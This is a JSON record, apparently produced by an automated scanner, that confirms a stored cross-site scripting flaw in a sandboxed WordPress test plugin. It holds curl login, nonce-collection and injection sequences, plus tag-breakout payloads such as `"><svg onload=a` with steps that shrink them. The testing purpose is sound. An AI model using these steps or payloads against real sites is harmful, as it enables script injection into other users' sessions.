@@ -1,0 +1,86 @@
+{
+  "O6": {
+    "evidence": "fresh login; benign contained and minimized stored probe 'eg_616ed8d79967f8c9\"><svg ' reproduced breakout tag_breakout",
+    "status": "supported"
+  },
+  "benign": {
+    "curl_sequence": [
+      "curl.exe -s -c eg-cookies.txt -b eg-cookies.txt \"http://127.0.0.1:8080/wp-login.php\"",
+      "curl.exe -s -c eg-cookies.txt -b eg-cookies.txt -X POST \"http://127.0.0.1:8080/wp-login.php\" --data-urlencode \"log=eg_subscriber\" --data-urlencode \"pwd=<sandbox-password>\" --data-urlencode \"wp-submit=Log In\" --data-urlencode \"testcookie=1\"",
+      "curl.exe -s -b eg-cookies.txt \"http://127.0.0.1:8080/?pagename=eg-bio\"  # harvest _wpnonce from the form",
+      "curl.exe -s -c eg-cookies.txt -b eg-cookies.txt -X POST \"http://127.0.0.1:8080/wp-admin/admin-ajax.php\" --data-urlencode \"_wpnonce=<harvested-from-reader-page>\" --data-urlencode \"action=eg_fixture_save_bio\" --data-urlencode \"bio=eg_0a8f9ee35a463f73\"",
+      "curl.exe -s -b eg-cookies.txt \"http://127.0.0.1:8080/?pagename=eg-bio\"  # reader render: token plus breakout suffix"
+    ],
+    "oracle_states": [
+      "text_node"
+    ],
+    "parameter": "bio",
+    "value": "eg_0a8f9ee35a463f73"
+  },
+  "hypothesis_id": "H-82a17dbd61fa",
+  "logged_in": true,
+  "minimized_probe": {
+    "curl_sequence": [
+      "curl.exe -s -c eg-cookies.txt -b eg-cookies.txt \"http://127.0.0.1:8080/wp-login.php\"",
+      "curl.exe -s -c eg-cookies.txt -b eg-cookies.txt -X POST \"http://127.0.0.1:8080/wp-login.php\" --data-urlencode \"log=eg_subscriber\" --data-urlencode \"pwd=<sandbox-password>\" --data-urlencode \"wp-submit=Log In\" --data-urlencode \"testcookie=1\"",
+      "curl.exe -s -b eg-cookies.txt \"http://127.0.0.1:8080/?pagename=eg-bio\"  # harvest _wpnonce from the form",
+      "curl.exe -s -c eg-cookies.txt -b eg-cookies.txt -X POST \"http://127.0.0.1:8080/wp-admin/admin-ajax.php\" --data-urlencode \"_wpnonce=<harvested-from-reader-page>\" --data-urlencode \"action=eg_fixture_save_bio\" --data-urlencode \"bio=eg_616ed8d79967f8c9`\"><svg \"",
+      "curl.exe -s -b eg-cookies.txt \"http://127.0.0.1:8080/?pagename=eg-bio\"  # reader render: token plus breakout suffix"
+    ],
+    "oracle_states": [
+      "tag_breakout"
+    ],
+    "parameter": "bio",
+    "token": "eg_616ed8d79967f8c9",
+    "trim_attempts": [
+      {
+        "accepted": true,
+        "oracle_states": [
+          "tag_breakout"
+        ],
+        "value": "eg_616ed8d79967f8c9\"><svg onload=a"
+      },
+      {
+        "accepted": true,
+        "oracle_states": [
+          "tag_breakout"
+        ],
+        "value": "eg_616ed8d79967f8c9\"><svg "
+      },
+      {
+        "accepted": false,
+        "oracle_states": [
+          "text_node"
+        ],
+        "value": "eg_616ed8d79967f8c9\"><"
+      },
+      {
+        "accepted": false,
+        "oracle_states": [
+          "text_node"
+        ],
+        "value": "eg_616ed8d79967f8c9\"><sv"
+      },
+      {
+        "accepted": false,
+        "oracle_states": [
+          "text_node"
+        ],
+        "value": "eg_616ed8d79967f8c9\"><svg"
+      }
+    ],
+    "value": "eg_616ed8d79967f8c9\"><svg ",
+    "variant": "html"
+  },
+  "mode": "stored_cross_request",
+  "plugin_slug": "eg-fixture-xss-vuln",
+  "reader_path": "/?pagename=eg-bio",
+  "template": {
+    "method": "POST",
+    "params": {
+      "action": "eg_fixture_save_bio"
+    },
+    "path": "/wp-admin/admin-ajax.php"
+  },
+  "verdict": "confirmed"
+}
